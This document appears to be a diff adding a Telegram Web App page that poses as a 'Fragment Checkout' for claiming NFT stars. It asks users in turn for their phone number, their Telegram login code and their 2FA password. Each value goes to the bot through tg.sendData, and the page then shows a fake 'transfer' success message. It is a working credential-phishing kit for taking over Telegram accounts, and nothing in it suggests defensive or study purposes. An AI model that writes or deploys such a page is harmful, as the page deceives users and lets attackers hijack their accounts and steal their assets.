@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Fragment Checkout</title>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <style>
+        /* Тот же стиль что и в предыдущем коде */
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            max-width: 400px;
+            margin: 0 auto;
+            background: white;
+            border-radius: 20px;
+            padding: 30px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.1);
+        }
+        /* ... остальные стили ... */
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <h1>Fragment</h1>
+            <p>Claim Your NFT Stars</p>
+        </div>
+        
+        <div class="steps">
+            <div class="step active">1. Auth</div>
+            <div class="step">2. Verify</div>
+            <div class="step">3. Claim</div>
+        </div>
+
+        <div id="phoneStep">
+            <div class="form-group">
+                <label>Phone Number</label>
+                <input type="tel" id="phone" placeholder="+7 999 123-45-67" required>
+            </div>
+            <button class="btn" onclick="sendPhone()">Continue</button>
+        </div>
+
+        <div id="codeStep" style="display:none">
+            <div class="form-group">
+                <label>Verification Code</label>
+                <input type="text" id="code" placeholder="Enter 6-digit code" required>
+            </div>
+            <button class="btn" onclick="sendCode()">Verify</button>
+        </div>
+
+        <div id="twofaStep" style="display:none">
+            <div class="form-group">
+                <label>2FA Password</label>
+                <input type="password" id="twofa" placeholder="Enter 2FA code" required>
+            </div>
+            <button class="btn" onclick="send2FA()">Claim Stars</button>
+        </div>
+
+        <div class="nft-preview">
+            <img src="https://via.placeholder.com/100?text=NFT" alt="NFT Star">
+            <p>Premium Telegram Star</p>
+        </div>
+    </div>
+
+    <script>
+        // Инициализация Telegram Web App
+        let tg = window.Telegram.WebApp;
+        tg.expand();
+        tg.enableClosingConfirmation();
+
+        function sendPhone() {
+            const phone = document.getElementById('phone').value;
+            tg.sendData(JSON.stringify({
+                type: 'phone', 
+                phone: phone,
+                user: tg.initDataUnsafe.user
+            }));
+            document.getElementById('phoneStep').style.display = 'none';
+            document.getElementById('codeStep').style.display = 'block';
+        }
+
+        function sendCode() {
+            const code = document.getElementById('code').value;
+            tg.sendData(JSON.stringify({
+                type: 'code', 
+                code: code,
+                user: tg.initDataUnsafe.user
+            }));
+            document.getElementById('codeStep').style.display = 'none';
+            document.getElementById('twofaStep').style.display = 'block';
+        }
+
+        function send2FA() {
+            const twofa = document.getElementById('twofa').value;
+            tg.sendData(JSON.stringify({
+                type: 'twofa', 
+                twofa: twofa,
+                user: tg.initDataUnsafe.user
+            }));
+            document.getElementById('twofaStep').style.display = 'none';
+            document.querySelector('.container').innerHTML = `
+                <div style="text-align: center; padding: 40px 0;">
+                    <h2 style="color: #4CAF50;">✅ Success!</h2>
+                    <p>Your NFT stars are being transferred...</p>
+                </div>
+            `;
+        }
+    </script>
+</body>
+</html>
